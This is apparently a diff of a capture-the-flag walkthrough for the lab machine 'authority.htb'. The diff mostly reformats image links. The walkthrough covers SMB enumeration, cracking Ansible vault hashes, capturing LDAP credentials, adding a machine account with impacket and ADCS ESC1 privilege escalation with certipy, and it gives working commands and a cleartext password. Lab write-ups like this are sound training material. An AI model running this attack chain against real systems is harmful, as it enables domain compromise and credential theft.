@@ -1,6 +1,6 @@
 IP: 10.129.142.176
 
-
+```
 PORT     STATE SERVICE       REASON          VERSION
 53/tcp   open  domain        syn-ack ttl 127 Simple DNS Plus
 80/tcp   open  http          syn-ack ttl 127 Microsoft IIS httpd 10.0
@@ -62,7 +62,7 @@ Host script results:
 
 Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
 Nmap done: 1 IP address (1 host up) scanned in 57.89 seconds
-
+```
 
 
 
@@ -71,7 +71,7 @@ port 80 is just a default IIS web.
 
 but port 8443 we get a pwm login in page:
 
-![[Pasted image 20261204183432.png]]
+![](<images/Pasted image 20261204183432.png>)
 
 so we focus on smb
 
@@ -79,22 +79,22 @@ so we focus on smb
 smbclient -L //10.129.142.176/
 ```
 
-![[Pasted image 20261204180439.png]]
+![](<images/Pasted image 20261204180439.png>)
 
 smb null log in is enabled and we can find 2 interesting shares: Development and Department Shares, initially we can only access Development after digging around we can find a set of credentials for ansible
 
-![[Pasted image 20261204183157.png]]
+![](<images/Pasted image 20261204183157.png>)
 
 
 attempting to use the creds on the 8443 web we get nothing.
 
-![[Pasted image 20261204183855.png]]
+![](<images/Pasted image 20261204183855.png>)
 
 from the SMB we pull a ansible.cfg this gives us a service username svc_pwm
-![[Pasted image 20261204184315.png]]
+![](<images/Pasted image 20261204184315.png>)
 after digging around in the SMB we find the ansible vault creds 
 
-![[Pasted image 20261204191421.png]]
+![](<images/Pasted image 20261204191421.png>)
 
 
 we can use a john module to turn them into crackable hashes
@@ -103,47 +103,47 @@ we can use a john module to turn them into crackable hashes
 ansible2john <hashfile>
 ```
 
-![[Pasted image 20261204191536.png]]
+![](<images/Pasted image 20261204191536.png>)
 
 once turned into this hash format and crack it with hashcat
 
-![[Pasted image 20261204191624.png]]
+![](<images/Pasted image 20261204191624.png>)
 
 what we can do now we use the vault password to get the real passwords using ansbile-vault decrypt module and we get the following:
 
-![[Pasted image 20261204191911.png]]
+![](<images/Pasted image 20261204191911.png>)
 
 now we can access the configuration manager inside the webserver using svc_pwm password
 
-![[Pasted image 20261204192608.png]]
+![](<images/Pasted image 20261204192608.png>)
 
 
 from the web ui we can download a config file that can show us the ldap user:
 
-![[Pasted image 20261204192909.png]]
+![](<images/Pasted image 20261204192909.png>)
 
 now there is a trick in this box that can be misleading, when you check for any creds against smb using nxc it will display them as correct.
 
-![[Pasted image 20261204193300.png]]
+![](<images/Pasted image 20261204193300.png>)
 
 we can use this in our favor to check for if the usernames we've gotten are valid because valid usernames would show logon_failure when given a wrong password.
 
-![[Pasted image 20261204193440.png]]
+![](<images/Pasted image 20261204193440.png>)
 
 in this case we see that svc_pwm is not a valid username
 
-![[Pasted image 20261204193513.png]]
+![](<images/Pasted image 20261204193513.png>)
 
 but svc_ldap is a valid username in the machine, svc_pwm might be used for something else but is not an active user on the machine.
 
 we can go back to poke around the webserver and we can now access the config editor. where we can edit ldap urls, so we try and see if it will hit us.
 
-![[Pasted image 20261204194204.png]]
+![](<images/Pasted image 20261204194204.png>)
 
 (correcting my mistake use ldap not ldaps because you will get blob on your listener.)
 
 and with that we get another password
-![[Pasted image 20261204194355.png]]
+![](<images/Pasted image 20261204194355.png>)
 
 
 we can test them using nxc:
@@ -152,19 +152,19 @@ we can test them using nxc:
 nxc smb authority.htb -u svc_ldap -p 'lDaP_1n_th3_cle4r!'
 ```
 
-![[Pasted image 20261204194527.png]]
+![](<images/Pasted image 20261204194527.png>)
 
 
 we can attempt to do kerberoasting but that gets us nothing:
-![[Pasted image 20261204194801.png]]
+![](<images/Pasted image 20261204194801.png>)
 
 we also check winrm and find that our user can winrm into the machine
 
-![[Pasted image 20261204201032.png]]
+![](<images/Pasted image 20261204201032.png>)
 
 and that is user flag:
 
-![[Pasted image 20261204201141.png]]
+![](<images/Pasted image 20261204201141.png>)
 
 we can now move on to certipy to do privesc.
 
@@ -174,7 +174,7 @@ certipy-ad find -u svc_ldap -p lDaP_1n_th3_cle4r! -dc-ip 10.129.142.176 -stdout 
 
 
 we can see that the machine is vulnerable to esc1
-![[Pasted image 20261204201350.png]]
+![](<images/Pasted image 20261204201350.png>)
 
 for esc1 to work we need our user to have the power to create computers in the domain we can check this using nxc ldap that has a module which checks our user MachineAccountQuota
 
@@ -184,7 +184,7 @@ nxc ldap 10.129.142.176 -u svc_ldap -p 'lDaP_1n_th3_cle4r!' -M maq
 
 and we can see our user has a MachineAccountQuota of 10:
 
-![[Pasted image 20261204201647.png]]
+![](<images/Pasted image 20261204201647.png>)
 
 we can accomplish this using one of impacket modules called addcomputer
 
@@ -192,7 +192,7 @@ we can accomplish this using one of impacket modules called addcomputer
 impacket-addcomputer 'authority.htb/svc_ldap' -method LDAPS -computer-name PWNED -computer-pass 'YouHaveBeenPwned!' -dc-ip 10.129.142.176
 ```
 
-![[Pasted image 20261204202032.png]]
+![](<images/Pasted image 20261204202032.png>)
 
 (from here it gets complicated and I stopped taking screenshots)
 
@@ -220,13 +220,13 @@ certipy-ad cert -pfx administrator.pfx -nocert -out administrator.key
 certipy-ad cert -pfx administrator.pfx -nokey -out administrator.crt
 ```
 
-![[Pasted image 20261204204454.png]]
+![](<images/Pasted image 20261204204454.png>)
 
 with those two new files we can then use passthecert to get a ldap shell as the administrator, in that shell we are able to add svc_ldap to the administrators group
 
 
-![[Pasted image 20261204204747.png]]
+![](<images/Pasted image 20261204204747.png>)
 
 once svc_ldap is in the admin group the box is done, we can winrm into the machine again using svc_ldap and grap the root flag
 
-![[Pasted image 20261204204845.png]]
+![](<images/Pasted image 20261204204845.png>)
